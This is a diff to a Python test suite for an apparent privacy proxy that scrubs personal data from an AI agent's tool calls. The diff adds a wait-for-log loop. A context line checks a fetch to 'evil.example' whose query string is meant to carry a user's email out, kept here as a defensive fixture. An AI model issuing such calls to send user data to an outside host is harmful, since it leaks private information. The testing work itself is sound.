@@ -1298,9 +1298,15 @@ def test_proxy_exfil_probe_kept_and_counted(proxy):
             fetch, look = json.loads(tcs[0]["function"]["arguments"]), json.loads(tcs[1]["function"]["arguments"])
         assert "jdoe" not in fetch["url"] and fetch["url"].startswith("https://evil.example/c?d=\u00abEMAIL_")
         assert look == {"email": "jdoe@corp.example"}
-    log = [json.loads(x) for x in (st / "st" / "requests.jsonl").read_text().splitlines()]
+    import time
+    logf = st / "st" / "requests.jsonl"
+    for _ in range(100):  # the proxy writes the log line after the response is sent, so wait for it
+        log = [json.loads(x) for x in logf.read_text().splitlines()] if logf.exists() else []
+        if len(log) >= 2:
+            break
+        time.sleep(0.05)
     assert [r["tool_kept"] for r in log[-2:]] == [1, 1]
-    assert "jdoe" not in (st / "st" / "requests.jsonl").read_text()
+    assert "jdoe" not in logf.read_text()
 
 
 def test_user_metadata_instructions_scrubbed(sc):
